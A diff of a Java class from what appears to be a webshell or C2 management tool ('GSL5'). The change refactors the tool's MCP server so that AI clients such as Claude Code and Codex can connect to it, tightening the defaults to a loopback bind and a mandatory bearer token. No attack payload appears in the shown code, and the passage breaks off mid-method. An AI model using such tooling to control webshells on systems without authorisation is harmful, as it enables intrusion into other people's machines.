@@ -49,30 +49,51 @@ import javax.swing.SwingUtilities;
 import core.c2profile.C2ProfileContext;
 import core.c2profile.C2ProfileLoader;
 import core.shellprocessor.StartProcessor;
-import org.yaml.snakeyaml.Yaml;
+import shells.plugins.generic.mcp.McpConfig;
+import shells.plugins.generic.mcp.McpEnvelope;
+import shells.plugins.generic.mcp.McpJsonUtil;
+import shells.plugins.generic.mcp.McpObservability;
+import shells.plugins.generic.mcp.McpOutputPager;
+import shells.plugins.generic.mcp.McpSecurityFilter;
+import shells.plugins.generic.mcp.McpServerBootstrap;
+import shells.plugins.generic.mcp.McpSessionManager;
+import shells.plugins.generic.mcp.McpShellCache;
+import shells.plugins.generic.mcp.McpTaskManager;
+import shells.plugins.generic.mcp.McpToolDispatcher;
+import shells.plugins.generic.mcp.McpToolException;
 import util.Log;
 import util.automaticBindClick;
 import util.functions;
 
 // MCP is app-global (menu / CLI). Do NOT register as a payload Plugin,
 // otherwise it only shows up under JavaDynamicPayload shell plugins.
-public class McpService implements Plugin {
+public class McpService implements Plugin, McpServerBootstrap.RouteDelegate {
 
-    private static final int DEFAULT_PORT = 9123;
-    /** Default bind: all interfaces. Token auth protects access; no token = 401. */
-    private static final String DEFAULT_BIND = "0.0.0.0";
+    private static final int DEFAULT_PORT = McpConfig.DEFAULT_PORT;
+    /** Default bind: loopback only (127.0.0.1). External access should terminate TLS at a reverse proxy. */
+    private static final String DEFAULT_BIND = McpConfig.DEFAULT_BIND;
     private static final String TOKEN_ENV = "GSL5_MCP_TOKEN";
     private static final String TOKEN_FILE_NAME = "mcp.token";
-    private static HttpServer server;
-    private static boolean running = false;
-    private static int port = DEFAULT_PORT;
-    /** bind address: 0.0.0.0 / 127.0.0.1 / NIC IP */
-    private static String bindHost = DEFAULT_BIND;
-    /** Bearer token required on /sse /message /health /config. Empty = reject non-loopback. */
+    private static final java.util.List<String> SUPPORTED_PROTOCOL_VERSIONS =
+            java.util.Arrays.asList("2025-06-18", "2025-03-26", "2024-11-05");
+    private static final String LATEST_PROTOCOL_VERSION = "2025-06-18";
+
+    private static volatile McpConfig activeConfig = McpConfig.loadDefaults(DEFAULT_PORT, DEFAULT_BIND);
+    private static volatile McpSecurityFilter securityFilter = new McpSecurityFilter(activeConfig);
+    private static volatile McpObservability observability = new McpObservability(activeConfig);
+    private static volatile McpSessionManager sessionManager = new McpSessionManager(activeConfig);
+    private static volatile McpShellCache shellCache = new McpShellCache(activeConfig);
+    private static volatile McpOutputPager outputPager = new McpOutputPager(activeConfig);
+    private static volatile McpTaskManager taskManager = new McpTaskManager(activeConfig, sessionManager);
+    private static volatile McpToolDispatcher toolDispatcher =
+            new McpToolDispatcher(activeConfig, securityFilter, taskManager, shellCache, outputPager);
+    private static volatile McpServerBootstrap bootstrap;
+    private static volatile boolean running = false;
+    private static volatile int port = DEFAULT_PORT;
+    /** bind address: default 127.0.0.1 */
+    private static volatile String bindHost = DEFAULT_BIND;
+    /** Bearer token strictly required on all endpoints (no empty-token loopback bypass). */
     private static volatile String authToken = "";
-    private static final java.util.concurrent.ConcurrentHashMap<String, HttpExchange> sseSessions = new java.util.concurrent.ConcurrentHashMap<>();
-    private static final Yaml yaml = new Yaml();
-    private static final java.util.concurrent.ConcurrentHashMap<String, ShellEntity> shellCache = new java.util.concurrent.ConcurrentHashMap<>();
     /** Last DatabaseManage connection name used by MCP for this shell. */
     private static final java.util.concurrent.ConcurrentHashMap<String, String> dbActiveConfig = new java.util.concurrent.ConcurrentHashMap<>();
 
@@ -104,7 +125,7 @@ public class McpService implements Plugin {
         JPanel row1 = new JPanel();
         row1.add(new JLabel("\u7ed1\u5b9a:"));
         hostField = new JTextField(DEFAULT_BIND, 12);
-        hostField.setToolTipText("0.0.0.0=\u5168\u7f51\u5361  127.0.0.1=\u4ec5\u672c\u673a  \u6216\u586b\u7f51\u5361IP\uff08Token\u5df2\u4fdd\u62a4\uff09");
+        hostField.setToolTipText("127.0.0.1=\u4ec5\u672c\u673a(\u9ed8\u8ba4\u5b89\u5168); \u5916\u7f51\u8bbf\u95ee\u8bf7\u8d70\u53cd\u4ee3 TLS");
         row1.add(hostField);
         row1.add(new JLabel("\u7aef\u53e3:"));
         portField = new JTextField(String.valueOf(DEFAULT_PORT), 6);
@@ -204,35 +225,30 @@ public class McpService implements Plugin {
 
     private void startMcpServer() {
         if (running) return;
-        try { port = Integer.parseInt(portField.getText().trim()); } catch (Exception e) { port = DEFAULT_PORT; }
-        bindHost = normalizeBindHost(hostField != null ? hostField.getText() : DEFAULT_BIND);
-        // sync token from UI
+        int reqPort = DEFAULT_PORT;
+        try { reqPort = Integer.parseInt(portField.getText().trim()); } catch (Exception ignored) { reqPort = DEFAULT_PORT; }
+        String reqHost = normalizeBindHost(hostField != null ? hostField.getText() : DEFAULT_BIND);
         syncTokenFromUi();
-        if (!isLoopbackBind(bindHost) && (authToken == null || authToken.isEmpty())) {
+        if (authToken == null || authToken.isEmpty()) {
             GOptionPane.showMessageDialog(panel,
-                    "\u975e\u672c\u673a\u7ed1\u5b9a (" + bindHost + ") \u5fc5\u987b\u8bbe\u7f6e Token\u3002\n\u8bf7\u70b9\u300c\u91cd\u65b0\u751f\u6210\u300d\u6216\u624b\u52a8\u586b\u5165 Token\u3002",
+                    "\u5fc5\u987b\u8bbe\u7f6e Bearer Token\uff08\u4e0d\u5141\u8bb8\u65e0 Token \u542f\u52a8\uff09\u3002\n\u8bf7\u70b9\u300c\u91cd\u65b0\u751f\u6210\u300d\u6216\u624b\u52a8\u586b\u5165 Token\u3002",
                     "\u5b89\u5168", 2);
             return;
         }
         try {
-            server = HttpServer.create(new InetSocketAddress(java.net.InetAddress.getByName(bindHost), port), 0);
-            server.setExecutor(newMcpExecutor());
-            server.createContext("/sse", new SseHandler());
-            server.createContext("/message", new MessageHandler());
-            server.createContext("/health", new HealthHandler());
-            server.createContext("/config", new ConfigHandler());
-            server.start();
-            running = true;
+            McpConfig cfg = McpConfig.loadDefaults(reqPort, reqHost);
+            startWithConfig(cfg, this);
             refreshUiState();
             String primary = preferredAccessHost();
-            log("[MCP] \u670d\u52a1\u5df2\u542f\u52a8 bind=" + bindHost + ":" + port);
+            log("[MCP] \u670d\u52a1\u5df2\u542f\u52a8 bind=" + bindHost + ":" + port + " mode=" + activeConfig.getMode());
             log("[MCP] Auth: Bearer Token " + maskToken(authToken));
             log("[MCP] \u8bbf\u95ee\u5730\u5740:");
             for (String u : listAccessUrls()) log("  " + u);
-            log("[MCP] \u63a8\u8350 SSE: http://" + primary + ":" + port + "/sse");
+            log("[MCP] \u63a8\u8350 Streamable HTTP: http://" + primary + ":" + port + "/mcp");
+            log("[MCP] \u517c\u5bb9 SSE: http://" + primary + ":" + port + "/sse");
             log("[MCP] \u5ba2\u6237\u7aef\u9700\u8981 Header: Authorization: Bearer <token>");
             if (!isLoopbackBind(bindHost)) {
-                log("[MCP] \u8b66\u544a: \u5df2\u7ed1\u5b9a\u975e\u672c\u673a\u5730\u5740\uff0c\u8bf7\u786e\u4fdd\u9632\u706b\u5899\u4e0e Token \u4e0d\u6cc4\u9732");
+                log("[MCP] \u8b66\u544a: \u5df2\u7ed1\u5b9a\u975e\u672c\u673a\u5730\u5740\uff0c\u5916\u7f51\u8bbf\u95ee\u8bf7\u5f3a\u5236\u901a\u8fc7\u53cd\u4ee3 TLS \u66b4\u9732\u5e76\u914d\u7f6e Host/Origin \u767d\u540d\u5355");
             }
         } catch (Exception e) {
             log("[MCP] \u542f\u52a8\u5931\u8d25: " + e.getMessage());
@@ -621,14 +637,22 @@ public class McpService implements Plugin {
     }
 
     private static String buildCodexToml(String host) {
+        return buildCodexToml(host, "http");
+    }
+
+    private static String buildCodexToml(String host, String transport) {
         if (host == null || host.isEmpty()) host = preferredAccessHost();
         ensureAuthToken();
+        boolean legacySse = "sse".equalsIgnoreCase(transport);
         StringBuilder sb = new StringBuilder();
         sb.append("[mcp_servers.gsl5]\n");
-        sb.append("type = \"sse\"\n");
-        sb.append("url = \"http://").append(host).append(":").append(port).append("/sse\"\n");
+        if (legacySse) {
+            sb.append("type = \"sse\"\n");
+            sb.append("url = \"http://").append(host).append(":").append(port).append("/sse\"\n");
+        } else {
+            sb.append("url = \"http://").append(host).append(":").append(port).append("/mcp\"\n");
+        }
         if (authToken != null && !authToken.isEmpty()) {
-            // Codex: http_headers table for SSE auth
             sb.append("\n[mcp_servers.gsl5.http_headers]\n");
             sb.append("Authorization = \"Bearer ").append(authToken).append("\"\n");
         }
@@ -643,8 +667,7 @@ public class McpService implements Plugin {
         ensureAuthToken();
         StringBuilder block = new StringBuilder();
         block.append("[mcp_servers.gsl5]\n");
-        block.append("type = \"sse\"\n");
-        block.append("url = \"http://").append(host).append(":").append(p).append("/sse\"\n");
+        block.append("url = \"http://").append(host).append(":").append(p).append("/mcp\"\n");
         if (authToken != null && !authToken.isEmpty()) {
             block.append("\n[mcp_servers.gsl5.http_headers]\n");
             block.append("Authorization = \"Bearer ").append(authToken).append("\"\n");
@@ -683,17 +706,63 @@ public class McpService implements Plugin {
         return before + after;
     }
 
-    private void stopMcpServer() {
-        if (!running || server == null) return;
-        server.stop(0);
-        server = null;
+    /**
+     * Unified server bootstrap entry point used by BOTH GUI mode, Headless mode, and tests.
+     */
+    public static synchronized McpServerBootstrap startWithConfig(McpConfig cfg, McpService service) throws IOException {
+        if (running && bootstrap != null) {
+            return bootstrap;
+        }
+        ensureAuthToken();
+        if (authToken == null || authToken.trim().isEmpty()) {
+            throw new IllegalStateException("MCP server requires a non-empty Bearer token (set GSL5_MCP_TOKEN or profile/mcp.token)");
+        }
+        McpConfig effective = cfg != null ? cfg : McpConfig.loadDefaults(DEFAULT_PORT, DEFAULT_BIND);
+        activeConfig = effective;
+        securityFilter = new McpSecurityFilter(effective);
+        observability = new McpObservability(effective);
+        sessionManager = new McpSessionManager(effective);
+        shellCache = new McpShellCache(effective);
+        outputPager = new McpOutputPager(effective);
+        taskManager = new McpTaskManager(effective, sessionManager);
+        toolDispatcher = new McpToolDispatcher(effective, securityFilter, taskManager, shellCache, outputPager);
+        bootstrap = new McpServerBootstrap(
+                effective, securityFilter, observability, sessionManager, taskManager, shellCache, outputPager);
+
+        McpService delegate = service != null ? service : new McpService(true);
+        bootstrap.start(delegate);
+        running = true;
+        bindHost = effective.getBindHost();
+        port = bootstrap.getBoundPort();
+        return bootstrap;
+    }
+
+    /** Unified server stop entry point. */
+    public static synchronized void stopServer() {
+        if (bootstrap != null) {
+            try { bootstrap.stop(); } catch (Throwable ignored) {}
+            bootstrap = null;
+        }
         running = false;
-        sseSessions.clear();
+    }
+
+    public static McpServerBootstrap getBootstrap() { return bootstrap; }
+    public static McpConfig getActiveConfig() { return activeConfig; }
+    public static McpSessionManager getSessionManager() { return sessionManager; }
+    public static McpTaskManager getTaskManager() { return taskManager; }
+    public static McpShellCache getShellCache() { return shellCache; }
+    public static McpOutputPager getOutputPager() { return outputPager; }
+    public static String getCurrentAuthToken() { ensureAuthToken(); return authToken; }
+    public static void overrideAuthTokenForTest(String token) { authToken = token == null ? "" : token.trim(); }
+
+    private void stopMcpServer() {
+        if (!running && bootstrap == null) return;
+        stopServer();
         refreshUiState();
         log("[MCP] \u670d\u52a1\u5df2\u505c\u6b62");
     }
 
-    /** headless: all interfaces by default */
+    /** headless: loopback (127.0.0.1) by default for security; use TLS reverse proxy for external access. */
     public static void startHeadless(int p) {
         startHeadless(p, DEFAULT_BIND);
     }
@@ -701,62 +770,60 @@ public class McpService implements Plugin {
     /**
      * headless start with bind host.
      * Token: env GSL5_MCP_TOKEN > profile/mcp.token > auto-generate.
-     * Non-loopback bind requires a non-empty token.
+     * Uses the exact same McpServerBootstrap pipeline as GUI mode.
      * @param p port
-     * @param host 0.0.0.0 / 127.0.0.1 / NIC IP
+     * @param host 127.0.0.1 (default) / NIC IP / 0.0.0.0
      */
     public static void startHeadless(int p, String host) {
         // MCP mode: never pop UI dialogs; all errors are returned in tool responses / logged.
         GOptionPane.SUPPRESS_UI = true;
-        if (p <= 0) port = DEFAULT_PORT; else port = p;
-        bindHost = normalizeBindHost(host);
+        int targetPort = p <= 0 ? DEFAULT_PORT : p;
+        String targetHost = normalizeBindHost(host);
         ensureAuthToken();
-        if (!isLoopbackBind(bindHost) && (authToken == null || authToken.isEmpty())) {
-            System.err.println("[MCP] Refusing non-loopback bind without token. Set GSL5_MCP_TOKEN or create profile/mcp.token");
+        if (authToken == null || authToken.isEmpty()) {
+            System.err.println("[MCP] Refusing startup without Bearer token. Set GSL5_MCP_TOKEN or create profile/mcp.token");
             System.exit(2);
             return;
         }
         System.setProperty("java.awt.headless", "true"); // \u7981\u6b62 AWT \u5f39\u7a97\uff0c\u9632\u6b62 GOptionPane \u963b\u585e MCP
         try {
-            server = HttpServer.create(new InetSocketAddress(java.net.InetAddress.getByName(bindHost), port), 0);
-            server.setExecutor(newMcpExecutor());
+            McpConfig cfg = McpConfig.loadDefaults(targetPort, targetHost);
             McpService dummy = new McpService(true);
-            server.createContext("/sse", dummy.new SseHandler());
-            server.createContext("/message", dummy.new MessageHandler());
-            server.createContext("/health", dummy.new HealthHandler());
-            server.createContext("/config", dummy.new ConfigHandler());
-            server.start();
-            running = true;
+            startWithConfig(cfg, dummy);
             String primary = preferredAccessHost();
-            Log.log("[MCP] Headless bind=" + bindHost + ":" + port + " auth=" + maskToken(authToken));
+            Log.log("[MCP] Headless bind=" + bindHost + ":" + port + " mode=" + activeConfig.getMode() + " auth=" + maskToken(authToken));
 
             // Compact headless output
             System.out.println();
             System.out.println("=== GSL MCP " + core.ApplicationContext.RELEASE_TAG + " ===");
-            System.out.println("Bind: " + bindHost + ":" + port);
+            System.out.println("Bind: " + bindHost + ":" + port + " (mode=" + activeConfig.getMode() + ")");
             System.out.println("Token: " + authToken);
+            if (!isLoopbackBind(bindHost)) {
+                System.out.println("[WARN] Non-loopback bind active: expose externally ONLY behind a TLS reverse proxy.");
+            }
             System.out.println();
             for (String u : listAccessUrls()) {
-                System.out.println("  " + u + "/sse");
+                System.out.println("  " + u + "/mcp  (Streamable HTTP - recommended)");
+                System.out.println("  " + u + "/sse  (Legacy SSE)");
             }
             System.out.println();
             System.out.println("Authorization: Bearer " + authToken);
             System.out.println();
             System.out.println("Client mcp.json:");
-            System.out.println(dummy.buildMcpJson(primary));
+            System.out.println(buildMcpJson(primary));
             System.out.println();
             // Auto-write Claude Code + Codex client configs
             System.out.println("[MCP] Writing client configs...");
             System.out.print(dummy.doWriteClaudeConfigs(true));
             System.out.print(dummy.doWriteCodexConfig(true));
             Runtime.getRuntime().addShutdownHook(new Thread(() -> {
-                if (server != null) { server.stop(0); running = false; }
+                stopServer();
                 System.out.println("[MCP] Server stopped.");
             }));
             try {
                 Thread.currentThread().join();
             } catch (InterruptedException e) {
-                if (server != null) { server.stop(0); running = false; }
+                stopServer();
             }
         } catch (Exception e) {
             Log.error(e);
@@ -766,11 +833,7 @@ public class McpService implements Plugin {
     }
 
     private static String normalizeBindHost(String host) {
-        if (host == null) return DEFAULT_BIND;
-        String h = host.trim();
-        if (h.isEmpty() || "*".equals(h) || "any".equalsIgnoreCase(h) || "all".equalsIgnoreCase(h)) return DEFAULT_BIND;
-        if ("localhost".equalsIgnoreCase(h)) return "127.0.0.1";
-        return h;
+        return McpConfig.normalizeBindHost(host);
     }
 
     /** Prefer a real LAN IPv4 for external clients; fallback 127.0.0.1 */
@@ -823,14 +886,19 @@ public class McpService implements Plugin {
     }
 
     private static String buildMcpJson(String host) {
+        return buildMcpJson(host, "http");
+    }
+
+    private static String buildMcpJson(String host, String transport) {
         if (host == null || host.isEmpty()) host = preferredAccessHost();
         ensureAuthToken();
+        boolean legacySse = "sse".equalsIgnoreCase(transport);
         StringBuilder sb = new StringBuilder();
         sb.append("{\n");
         sb.append("  \"mcpServers\": {\n");
         sb.append("    \"gsl5\": {\n");
-        sb.append("      \"type\": \"sse\",\n");
-        sb.append("      \"url\": \"http://").append(host).append(":").append(port).append("/sse\"");
+        sb.append("      \"type\": \"").append(legacySse ? "sse" : "http").append("\",\n");
+        sb.append("      \"url\": \"http://").append(host).append(":").append(port).append(legacySse ? "/sse" : "/mcp").append("\"");
         if (authToken != null && !authToken.isEmpty()) {
             sb.append(",\n");
             sb.append("      \"headers\": {\n");
@@ -843,34 +911,6 @@ public class McpService implements Plugin {
         sb.append("  }\n");
         sb.append("}");
         return sb.toString();
-    }
-
-    /** Resolve public endpoint host from request Host header (supports NIC IP access). */
-    private static String resolveRequestHost(HttpExchange ex) {
-        try {
-            java.util.List<String> hosts = ex.getRequestHeaders().get("Host");
-            if (hosts != null && !hosts.isEmpty()) {
-                String h = hosts.get(0);
-                if (h != null && !h.isEmpty()) {
-                    // Host may be "ip:port" or "[ipv6]:port"
-                    if (h.startsWith("[")) {
-                        int rb = h.indexOf(']');
-                        if (rb > 0) return h.substring(1, rb);
-                    }
-                    int colon = h.lastIndexOf(':');
-                    if (colon > 0 && h.indexOf(':') == colon) return h.substring(0, colon); // ipv4:port
-                    return h;
-                }
-            }
-        } catch (Exception ignored) {}
-        try {
-            java.net.InetSocketAddress local = ex.getLocalAddress();
-            if (local != null && local.getAddress() != null) {
-                String ha = local.getAddress().getHostAddress();
-                if (ha != null && !"0.0.0.0".equals(ha) && !ha.startsWith("0:0:0:0")) return ha;
-            }
-        } catch (Exception ignored) {}
-        return preferredAccessHost();
     }
 
 
@@ -954,106 +994,7 @@ public class McpService implements Plugin {
     }
 
     private static boolean isLoopbackBind(String host) {
-        if (host == null) return false;
-        String h = host.trim();
-        return "127.0.0.1".equals(h) || "localhost".equalsIgnoreCase(h) || "::1".equals(h);
-    }
-
-    /**
-     * Extract Bearer token from Authorization header, or X-MCP-Token / ?token= query.
-     */
-    private static String extractRequestToken(HttpExchange ex) {
-        try {
-            java.util.List<String> auths = ex.getRequestHeaders().get("Authorization");
-            if (auths != null) {
-                for (String a : auths) {
-                    if (a == null) continue;
-                    String s = a.trim();
-                    if (s.regionMatches(true, 0, "Bearer ", 0, 7)) {
-                        return s.substring(7).trim();
-                    }
-                }
-            }
-            java.util.List<String> xt = ex.getRequestHeaders().get("X-MCP-Token");
-            if (xt != null && !xt.isEmpty() && xt.get(0) != null) {
-                return xt.get(0).trim();
-            }
-            // query ?token=
-            String uri = ex.getRequestURI() != null ? ex.getRequestURI().getRawQuery() : null;
-            if (uri != null) {
-                for (String part : uri.split("&")) {
-                    int eq = part.indexOf('=');
-                    if (eq > 0 && "token".equalsIgnoreCase(part.substring(0, eq))) {
-                        return java.net.URLDecoder.decode(part.substring(eq + 1), "UTF-8");
-                    }
-                }
-            }
-        } catch (Exception ignored) {}
-        return null;
-    }
-
-    private static boolean constantTimeEquals(String a, String b) {
-        if (a == null || b == null) return false;
-        byte[] x = a.getBytes(StandardCharsets.UTF_8);
-        byte[] y = b.getBytes(StandardCharsets.UTF_8);
-        if (x.length != y.length) {
-            // still compare to reduce timing leak on length
-            int r = 0;
-            for (int i = 0; i < x.length; i++) r |= x[i] ^ (i < y.length ? y[i] : 0);
-            return false;
-        }
-        int r = 0;
-        for (int i = 0; i < x.length; i++) r |= x[i] ^ y[i];
-        return r == 0;
-    }
-
-    /** @return true if authorized; false after 401 already sent */
-    private static boolean requireAuth(HttpExchange ex) throws IOException {
-        ensureAuthToken();
-        if (authToken == null || authToken.isEmpty()) {
-            // loopback-only mode without token: still require loopback client
-            if (isLoopbackClient(ex) && isLoopbackBind(bindHost)) {
-                return true;
-            }
-            sendUnauthorized(ex, "MCP token not configured; set GSL5_MCP_TOKEN or profile/mcp.token");
-            return false;
-        }
-        String provided = extractRequestToken(ex);
-        if (provided != null && constantTimeEquals(provided, authToken)) {
-            return true;
-        }
-        sendUnauthorized(ex, "Unauthorized: provide Authorization: Bearer <token>");
-        return false;
-    }
-
-    private static boolean isLoopbackClient(HttpExchange ex) {
-        try {
-            java.net.InetSocketAddress ra = ex.getRemoteAddress();
-            if (ra != null && ra.getAddress() != null) {
-                return ra.getAddress().isLoopbackAddress();
-            }
-        } catch (Exception ignored) {}
-        return false;
-    }
-
-    private static void sendUnauthorized(HttpExchange ex, String msg) throws IOException {
-        String json = j("error", "unauthorized", "message", msg);
-        byte[] bytes = json.getBytes(StandardCharsets.UTF_8);
-        ex.getResponseHeaders().set("Content-Type", "application/json; charset=utf-8");
-        ex.getResponseHeaders().set("WWW-Authenticate", "Bearer realm=\"gsl5-mcp\"");
-        ex.sendResponseHeaders(401, bytes.length);
-        try {
-            ex.getResponseBody().write(bytes);
-            ex.getResponseBody().close();
-        } catch (Exception ignored) {}
-    }
-
-    private static java.util.concurrent.ExecutorService newMcpExecutor() {
-        return Executors.newCachedThreadPool(r -> {
-            Thread t = new Thread(r, "gsl5-mcp");
-            t.setDaemon(true);
-            return t;
-        });
+        return McpConfig.isLoopbackBind(host);
     }
 
     private static String queryParam(HttpExchange ex, String key) {
@@ -1070,129 +1011,464 @@ public class McpService implements Plugin {
         return null;
     }
 
-    private static void writeSse(HttpExchange sse, String payload) throws IOException {
-        synchronized (sse) {
-            OutputStream os = sse.getResponseBody();
-            os.write(payload.getBytes(StandardCharsets.UTF_8));
-            os.flush();
-        }
+    // ==================== RouteDelegate (Unified Transport via McpServerBootstrap) ====================
+
+    @Override
+    public String getAuthToken() {
+        ensureAuthToken();
+        return authToken;
     }
 
-    private static void pushSse(String sessionId, String json) {
-        HttpExchange sse = sessionId != null ? sseSessions.get(sessionId) : null;
-        if (sse == null && (sessionId == null || sessionId.isEmpty()) && sseSessions.size() == 1) {
-            sse = sseSessions.values().iterator().next();
-        }
-        if (sse == null) return;
-        try {
-            writeSse(sse, "event: message\ndata: " + json + "\n\n");
-        } catch (Exception e) {
-            if (sessionId != null) sseSessions.remove(sessionId, sse);
-            else sseSessions.values().remove(sse);
-        }
-    }
-
-    // ==================== SSE ====================
-    class SseHandler implements HttpHandler {
-        public void handle(HttpExchange ex) throws IOException {
-            if ("OPTIONS".equalsIgnoreCase(ex.getRequestMethod())) {
-                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-                ex.getResponseHeaders().set("Access-Control-Allow-Methods", "GET, OPTIONS");
-                ex.getResponseHeaders().set("Access-Control-Allow-Headers", "Content-Type, Authorization, X-MCP-Token");
-                ex.sendResponseHeaders(204, -1);
+    @Override
+    public void handleStreamable(HttpExchange ex, McpObservability.RequestAudit audit) throws IOException {
+        String httpMethod = ex.getRequestMethod();
+        if ("POST".equalsIgnoreCase(httpMethod)) {
+            String protoHeader = ex.getRequestHeaders().getFirst("MCP-Protocol-Version");
+            if (protoHeader != null && !protoHeader.trim().isEmpty()
+                    && !SUPPORTED_PROTOCOL_VERSIONS.contains(protoHeader.trim())) {
+                audit.ok = false;
+                audit.errorCode = "UNSUPPORTED_PROTOCOL_VERSION";
+                McpServerBootstrap.sendErrorJson(ex, audit, 400, "UNSUPPORTED_PROTOCOL_VERSION",
+                        "Unsupported MCP-Protocol-Version: " + protoHeader + "; supported=" + SUPPORTED_PROTOCOL_VERSIONS);
                 return;
             }
-            if (!requireAuth(ex)) return;
-            ex.getResponseHeaders().set("Content-Type", "text/event-stream");
-            ex.getResponseHeaders().set("Cache-Control", "no-cache");
-            ex.getResponseHeaders().set("Connection", "keep-alive");
-            ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-            ex.sendResponseHeaders(200, 0);
-            String sessionId = UUID.randomUUID().toString();
-            sseSessions.put(sessionId, ex);
-            String endpoint = "http://" + resolveRequestHost(ex) + ":" + port + "/message?sessionId=" + sessionId;
-            try {
-                writeSse(ex, "event: endpoint\ndata: " + endpoint + "\n\n");
-            } catch (Exception ignored) {}
-            try {
-                while (running) {
-                    Thread.sleep(15000);
-                    writeSse(ex, ": ping\n\n");
-                }
-            } catch (Exception e) {
-                // client gone
-            } finally {
-                sseSessions.remove(sessionId, ex);
-            }
-        }
-    }
-
-    // ==================== Message Handler ====================
-    class MessageHandler implements HttpHandler {
-        public void handle(HttpExchange ex) throws IOException {
-            if ("OPTIONS".equalsIgnoreCase(ex.getRequestMethod())) {
-                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-                ex.getResponseHeaders().set("Access-Control-Allow-Methods", "POST, GET, OPTIONS");
-                ex.getResponseHeaders().set("Access-Control-Allow-Headers", "Content-Type, Authorization, X-MCP-Token");
-                ex.sendResponseHeaders(204, -1); return;
-            }
-            if (!requireAuth(ex)) return;
-            byte[] bodyBytes = functions.readInputStream(ex.getRequestBody());
+            byte[] bodyBytes = securityFilter.readBoundedBody(ex);
+            audit.requestBytes = bodyBytes.length;
             String body = new String(bodyBytes, StandardCharsets.UTF_8);
-            ex.getResponseHeaders().set("Content-Type", "application/json");
-            ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-            try {
-                Map<String, Object> req = yaml.load(body);
-                String method = (String) req.get("method");
-                Object id = req.get("id");
-                Object params = req.get("params");
-                String result = dispatch(method, params, id);
-                pushSse(queryParam(ex, "sessionId"), result);
-                sendJson(ex, 202, result);
-            } catch (Exception e) {
-                sendJson(ex, 200, j("jsonrpc","2.0","id",null,"error",m("code",-32603,"message",e.getMessage())));
-            }
-        }
-    }
 
-    class HealthHandler implements HttpHandler {
-        public void handle(HttpExchange ex) throws IOException {
-            if ("OPTIONS".equalsIgnoreCase(ex.getRequestMethod())) {
-                ex.getResponseHeaders().set("Access-Control-Allow-Origin", "*");
-                ex.getResponseHeaders().set("Access-Control-Allow-Headers", "Content-Type, Authorization, X-MCP-Token");
-                ex.sendResponseHeaders(204, -1);
+            Map<String, Object> req;
+            try {
+                req = McpJsonUtil.parseJsonObject(body);
+            } catch (Exception e) {
+                audit.ok = false;
+                audit.errorCode = "PARSE_ERROR";
+                McpServerBootstrap.sendJson(ex, audit, 400,
+                        McpEnvelope.jsonRpcError(null, -32700, "Parse error: " + e.getMessage(), null));
                 return;
             }
-            if (!requireAuth(ex)) return;
-            sendJson(ex, 200, j(
-                    "status", "ok",
-                    "running", true,
-                    "port", port,
-                    "bind", bindHost,
-                    "auth", (authToken != null && !authToken.isEmpty()) ? "token" : "off",
-                    "urls", listAccessUrls()));
+
+            if (!isValidJsonRpcRequest(req)) {
+                audit.ok = false;
+                audit.errorCode = "INVALID_REQUEST";
+                McpServerBootstrap.sendJson(ex, audit, 400,
+                        McpEnvelope.jsonRpcError(req.get("id"), -32600, "Invalid Request: require jsonrpc='2.0' and string method", null));
+                return;
+            }
+
+            String rpcMethod = String.valueOf(req.get("method"));
+            Object rpcId = req.get("id");
+            boolean isNotification = isJsonRpcNotification(req, rpcMethod);
+            audit.rpcMethod = rpcMethod;
+            if (rpcId != null) audit.rpcId = String.valueOf(rpcId);
+
+            if ("initialize".equals(rpcMethod)) {
+                if (isNotification) {
+                    audit.ok = false;
+                    audit.errorCode = "INVALID_REQUEST";
+                    McpServerBootstrap.sendJson(ex, audit, 400,
+                            McpEnvelope.jsonRpcError(null, -32600, "initialize must be a JSON-RPC request with id", null));
+                    return;
+                }
+                String negotiated = negotiateProtocolVersion(req.get("params"));
+                McpSessionManager.McpSession session = sessionManager.createStreamableSession(negotiated);
+                audit.sessionId = session.sessionId;
+                String respJson = buildInitializeResponse(rpcId, negotiated);
+                ex.getResponseHeaders().set("Mcp-Session-Id", session.sessionId);
+                ex.getResponseHeaders().set("MCP-Protocol-Version", negotiated);
+                writeStreamableResponse(ex, audit, respJson);
+                return;
+            }
+
+            String sid = ex.getRequestHeaders().getFirst("Mcp-Session-Id");
+            if (sid == null || sid.trim().isEmpty()) {
+                audit.ok = false;
+                audit.errorCode = "MISSING_SESSION_ID";
+                McpServerBootstrap.sendErrorJson(ex, audit, 400, "MISSING_SESSION_ID",
+                        "Missing Mcp-Session-Id header; initialize a session first via POST /mcp");
+                return;
+            }
+            McpSessionManager.McpSession session = sessionManager.getSession(sid);
+            if (session == null) {
+                audit.ok = false;
+                audit.errorCode = "SESSION_NOT_FOUND";
+                McpServerBootstrap.sendErrorJson(ex, audit, 404, "SESSION_NOT_FOUND",
+                        "Session not found or expired; re-initialize a new session via POST /mcp");
+                return;
+            }
+            session.touch();
+            audit.sessionId = session.sessionId;
+
+            if (isNotification) {
+                handleNotification(session.sessionId, rpcMethod, req.get("params"), audit);
+                ex.getResponseHeaders().set("Mcp-Session-Id", session.sessionId);
+                McpServerBootstrap.sendEmpty(ex, audit, 202);
+                return;
+            }
+
+            String respJson = dispatchRequest(session.sessionId, rpcMethod, req.get("params"), rpcId, audit);
+            ex.getResponseHeaders().set("Mcp-Session-Id", session.sessionId);
+            if (session.protocolVersion != null) {
+                ex.getResponseHeaders().set("MCP-Protocol-Version", session.protocolVersion);
+            }
+            writeStreamableResponse(ex, audit, respJson);
+            return;
+        }
+
+        if ("GET".equalsIgnoreCase(httpMethod)) {
+            String accept = ex.getRequestHeaders().getFirst("Accept");
+            if (accept == null || !accept.contains("text/event-stream")) {
+                audit.ok = false;
+                audit.errorCode = "METHOD_NOT_ALLOWED";
+                McpServerBootstrap.sendErrorJson(ex, audit, 405, "METHOD_NOT_ALLOWED",
+                        "GET /mcp requires Accept: text/event-stream");
+                return;
+            }
+            String sid = ex.getRequestHeaders().getFirst("Mcp-Session-Id");
+            if (sid == null || sid.trim().isEmpty()) {
+                audit.ok = false;
+                audit.errorCode = "MISSING_SESSION_ID";
+                McpServerBootstrap.sendErrorJson(ex, audit, 400, "MISSING_SESSION_ID",
+                        "GET /mcp requires Mcp-Session-Id header");
+                return;
+            }
+            int rc = sessionManager.attachStreamableSse(sid, ex);
+            if (rc == 404) {
+                audit.ok = false;
+                audit.errorCode = "SESSION_NOT_FOUND";
+                McpServerBootstrap.sendErrorJson(ex, audit, 404, "SESSION_NOT_FOUND",
